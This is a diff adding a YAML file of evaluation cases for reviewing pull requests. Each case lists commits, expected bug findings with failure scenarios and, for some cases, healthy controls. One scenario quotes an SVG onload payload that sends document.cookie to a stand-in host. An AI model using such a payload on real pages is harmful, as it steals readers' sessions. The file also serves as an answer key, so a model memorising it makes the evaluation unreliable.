@@ -1,0 +1,41 @@
+cases:
+  - name: pr-71
+    base: d7d6ea707ec4aa7dc5f78b427f74d2b24ef36b98
+    head: 5962796643f0b5a841f6c92c263970f5610b826a
+    expected_findings:
+      - file: scripts/view-use.mjs
+        line: 22
+        severity: important
+        summary: "view-use.mjs imports classifyAll from view-state.mjs, but view-state.mjs only exports classifyForFamily, so the ES module fails to link and `npm run view:use` crashes before doing anything."
+        failure_scenario: "Running `npm run view:use tma` stops at once with \"The requested module './view-state.mjs' does not provide an export named 'classifyAll'\", and the view is never switched."
+    source: fixed in PR 73
+  - name: pr-16
+    base: ecd2775159d48c4ec38d15e820cc0b84b0a1320c
+    head: fd10865fcda1d1e9d75cc9e41f2be3e19d360b6a
+    expected_findings:
+      - file: src/app/custom1-module/cenlib-map/services/shelf-mapping.service.ts
+        line: 40
+        severity: important
+        summary: "ShelfMappingService (and ShelfMapSvgComponent) inject HttpClient, but the web-components bootstrap module in src/app/app.module.ts does not provide it. The host builds the custom element with that module's injector, so construction throws NullInjectorError and the Shelf Map button never mounts. Unit tests pass only because TestBed supplies HttpClient itself."
+        failure_scenario: "A reader opens a record with a Sourasky holding; the console shows \"NullInjectorError: No provider for HttpClient\" and no Shelf Map button appears in the Get It panel."
+      - file: src/app/custom1-module/cenlib-map/shelf-map-svg/shelf-map-svg.component.ts
+        line: 182
+        severity: important
+        summary: "Floor-plan SVG text fetched over HTTP from the CDN is passed to bypassSecurityTrustHtml and rendered through innerHTML with no cleaning, so any script, on* handler or javascript: link in the file runs on the Primo page."
+        failure_scenario: "A floor plan uploaded as floor_1.svg contains <svg onload=\"fetch('https://x.example/?c='+document.cookie)\">; every reader who opens the map runs that code in the Primo origin."
+      - file: src/app/custom1-module/cenlib-map/cenlib-map-button.component.ts
+        line: 105
+        severity: important
+        summary: "The button reads the UI language once, from the URL, in its constructor. It then moves its own host element into the native Locate button's slot, where the host does not recreate it on an in-app language switch, so the label stays in the language the page first loaded in."
+        failure_scenario: "A reader loads a record with lang=he, switches the interface to English from the language menu, and the Shelf Map button still shows its Hebrew label until the page is reloaded."
+    source: "fixed in PR 17, PR 107, PR 44"
+  - name: pr-58
+    base: 2c368c0d87baf96eff9564c41aa2c9fe472111c7
+    head: 11841f80629d9163528517958db605d4090e813c
+    expected_findings: []
+    source: healthy control for pr-71
+  - name: pr-109
+    base: 70b26e995500a0778f70202fb2c892b8b22cf12f
+    head: c07863a0c3378116f0d2e4c9f8eb2548880544eb
+    expected_findings: []
+    source: healthy control for pr-16
